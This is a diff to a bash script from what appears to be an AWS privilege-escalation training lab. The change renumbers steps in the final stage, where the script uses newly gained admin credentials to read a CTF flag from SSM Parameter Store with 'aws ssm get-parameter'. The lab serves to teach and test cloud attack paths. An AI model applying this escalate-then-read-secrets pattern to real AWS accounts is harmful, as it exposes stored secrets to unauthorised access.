@@ -328,16 +328,14 @@ echo "IAM changes can take up to 15 seconds to be effective..."
 sleep 15
 echo -e "${GREEN}✓ Policy propagation complete${NC}\n"
 
-# [OBSERVATION] Step 10: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 10: Escalation proven by CTF flag capture${NC}"
 use_readonly_creds
 echo ""
 
-# [EXPLOIT] Step 11: Capture the CTF flag
+# [EXPLOIT] Step 10: Capture the CTF flag
 # The starting user now has AdministratorAccess attached, which grants ssm:GetParameter
 # implicitly. Use those credentials to read the scenario flag from SSM Parameter Store.
 use_starting_creds
-echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/glue-007-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
